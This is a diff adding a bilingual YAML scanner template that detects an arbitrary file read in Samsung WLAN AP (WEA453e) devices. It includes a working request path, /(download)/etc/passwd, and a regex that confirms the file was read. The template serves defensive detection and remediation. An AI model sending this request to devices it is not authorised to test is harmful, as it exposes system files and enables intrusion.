@@ -1,0 +1,93 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-samsung-wlan-ap-wea453e-lfi
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 首页指纹确认 Samsung WLAN AP 设备
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /(download)/etc/passwd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 利用下载路由读取 /etc/passwd 验证任意文件读取
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: Samsung WLAN AP
+    Logic: ''
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: and
+    SpecialRules: []
+  - MatchType: header
+    ResponseIndex: 1
+    Target: header
+    Condition: contains
+    Content: application/octet-stream
+    Logic: and
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 1
+    Target: body
+    Condition: regex
+    Content: 'root:[^:]*:[0-9]*:[0-9]*:[^:]*:/root:/bin/bash'
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: ''
+CvssScore: '8.2'
+Fingerprint: ''
+Lang: []
+Tags: [lfi]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Samsung WLAN AP (WEA453e) 任意文件读取
+    Description: |
+      Samsung WLAN AP 设备（WEA453e 等）的下载路由 /(<name>) 未过滤路径分隔符，
+      /(download)/etc/passwd 可直接读取任意系统文件。
+      判定依据（**强特征回显**）：第 1 步首页确认 Samsung WLAN AP 设备指纹；
+      第 2 步响应为 200、Content-Type 为 application/octet-stream 且正文命中
+      /etc/passwd 的 root 行专属正则，只有文件真的被读取才回显，误报率极低。
+      已知边界：仅覆盖该下载路由实现；固件改版后路由路径变化会漏报。
+    Solution: |
+      升级设备固件到官方修复版本；对下载路由做路径规范化与白名单限制，
+      管理接口仅暴露在管理网络。
+  en:
+    Name: Samsung WLAN AP (WEA453e) Arbitrary File Read
+    Description: |
+      The download route /(<name>) of Samsung WLAN AP devices (WEA453e etc.) does not
+      filter path separators; /(download)/etc/passwd reads arbitrary system files.
+      Detection (strong echo): step 1 confirms the Samsung WLAN AP fingerprint on the
+      homepage; step 2 expects 200 with Content-Type application/octet-stream and a body
+      matching the dedicated root line regex of /etc/passwd — echoed only when the file
+      is actually read, so false positives are minimal.
+      Known limits: only this download-route implementation is covered; firmware revisions
+      changing the route will be missed.
+    Solution: |
+      Upgrade the device firmware to the official fixed build; normalize and whitelist
+      paths on the download route and keep the admin interface on the management network.
